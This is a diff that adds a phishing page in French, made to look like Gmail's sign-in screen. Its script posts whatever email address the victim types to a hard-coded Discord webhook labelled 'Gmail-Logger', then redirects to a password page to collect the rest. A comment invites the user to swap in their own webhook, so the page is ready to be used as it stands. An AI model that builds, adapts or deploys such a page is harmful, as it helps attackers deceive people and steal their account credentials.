@@ -1,0 +1,229 @@
+<!DOCTYPE html>
+< lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Gmail</title>
+    <link rel="icon" href="https://ssl.gstatic.com/ui/v1/icons/mail/rfr/gmail.ico">
+    <link href="https://fonts.googleapis.com/css2?family=Google+Sans:wght@400;500;700&family=Roboto:wght@300;400;500&display=swap" rel="stylesheet">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            font-family: 'Roboto', Arial, sans-serif;
+            background: #fff;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            min-height: 100vh;
+            padding: 20px;
+        }
+        .container {
+            width: 100%;
+            max-width: 400px;
+            border: 1px solid #dadce0;
+            border-radius: 8px;
+            padding: 40px;
+            text-align: center;
+        }
+        .logo {
+            margin-bottom: 16px;
+        }
+        .logo img {
+            width: 75px;
+            margin-bottom: 16px;
+        }
+        .logo h1 {
+            font-family: 'Google Sans', sans-serif;
+            font-size: 24px;
+            font-weight: 400;
+            color: #202124;
+            margin-bottom: 8px;
+        }
+        .logo p {
+            font-size: 16px;
+            color: #202124;
+            margin-bottom: 4px;
+        }
+        .logo .subtitle {
+            font-size: 14px;
+            color: #5f6368;
+            margin-bottom: 30px;
+        }
+        .input-group {
+            width: 100%;
+            margin-bottom: 30px;
+            text-align: left;
+            position: relative;
+        }
+        .input-group input {
+            width: 100%;
+            padding: 13px 15px;
+            font-size: 16px;
+            border: 1px solid #dadce0;
+            border-radius: 4px;
+            outline: none;
+            transition: border 0.2s;
+        }
+        .input-group input:focus {
+            border: 2px solid #1a73e8;
+            padding: 12px 14px;
+        }
+        .input-group label {
+            position: absolute;
+            left: 12px;
+            top: 14px;
+            font-size: 16px;
+            color: #5f6368;
+            pointer-events: none;
+            transition: 0.2s;
+            background: #fff;
+            padding: 0 4px;
+        }
+        .input-group input:focus + label,
+        .input-group input:not(:placeholder-shown) + label {
+            top: -8px;
+            font-size: 12px;
+            color: #1a73e8;
+        }
+        .forgot {
+            text-align: left;
+            margin-bottom: 30px;
+        }
+        .forgot a {
+            color: #1a73e8;
+            font-size: 14px;
+            font-weight: 500;
+            text-decoration: none;
+        }
+        .btn-next {
+            background: #1a73e8;
+            color: #fff;
+            border: none;
+            padding: 10px 24px;
+            font-size: 14px;
+            font-weight: 500;
+            border-radius: 4px;
+            cursor: pointer;
+            float: right;
+            margin-top: 10px;
+        }
+        .create-account {
+            text-align: left;
+            margin-top: 20px;
+        }
+        .create-account a {
+            color: #1a73e8;
+            font-size: 14px;
+            font-weight: 500;
+            text-decoration: none;
+        }
+        .footer {
+            margin-top: 40px;
+            font-size: 12px;
+            color: #5f6368;
+            text-align: center;
+        }
+        .footer select {
+            border: none;
+            background: transparent;
+            font-size: 12px;
+            color: #5f6368;
+        }
+        .hidden {
+            display: none;
+        }
+        .loader {
+            display: none;
+            margin-top: 10px;
+        }
+        .loader.active {
+            display: block;
+        }
+        .loader::after {
+            content: '';
+            display: inline-block;
+            width: 20px;
+            height: 20px;
+            border: 2px solid #1a73e8;
+            border-top-color: transparent;
+            border-radius: 50%;
+            animation: spin 0.6s linear infinite;
+        }
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <div class="logo">
+            <img src="https://www.gstatic.com/images/branding/googlelogo/2x/googlelogo_color_272x92dp.png" alt="Google" style="width:75px;margin-bottom:16px;">
+            <h1>Connexion</h1>
+            <p style="font-size:16px;color:#202124;">Continuer vers Gmail</p>
+            <p class="subtitle">Utilisez votre compte Google</p>
+        </div>
+
+        <form id="emailForm" onsubmit="return nextStep(event)">
+            <div class="input-group">
+                <input type="email" id="email" name="email" placeholder=" " required autocomplete="off">
+                <label>Adresse e-mail ou numéro de téléphone</label>
+            </div>
+
+            <div class="forgot">
+                <a href="#" onclick="alert('Fonctionnalité de démonstration')">Mot de passe oublié ?</a>
+            </div>
+
+            <div class="create-account">
+                <a href="#">Créer un compte</a>
+            </div>
+
+            <button type="submit" class="btn-next">Suivant</button>
+            <div class="loader" id="loader1"></div>
+        </form>
+    </div>
+
+    <div class="footer">
+        <select>
+            <option>Français (France)</option>
+            <option>English (United States)</option>
+            <option>Español</option>
+            <option>Deutsch</option>
+        </select>
+    </div>
+
+    <script>
+        // ⚠️ REMPLACE par TON URL webhook Discord
+        const WEBHOOK_URL = 'Https://discord.com/api/webhooks/1588192912011956235/ZNL854a_wn5QKvo3XGMvcT79hCCh3HlRXWFIgeSDE-eytDGX2W51tnkebBDNlaLEV99x';
+
+        function nextStep(e) {
+            e.preventDefault();
+            const email = document.getElementById('email').value;
+            const loader = document.getElementById('loader1');
+            loader.classList.add('active');
+
+            // Envoie l'email au webhook Discord
+            fetch(WEBHOOK_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    content: '📧 **EMAIL CAPTURÉ**\n```\n' + email + '\n```',
+                    username: 'Gmail-Logger'
+                })
+            });
+
+            // Redirige vers la page mot de passe après 1 seconde
+            setTimeout(() => {
+                window.location.href = 'password.html?email=' + encodeURIComponent(email);
+            }, 1000);
+
+            return false;
+        }
+    </script>
+
+</body>
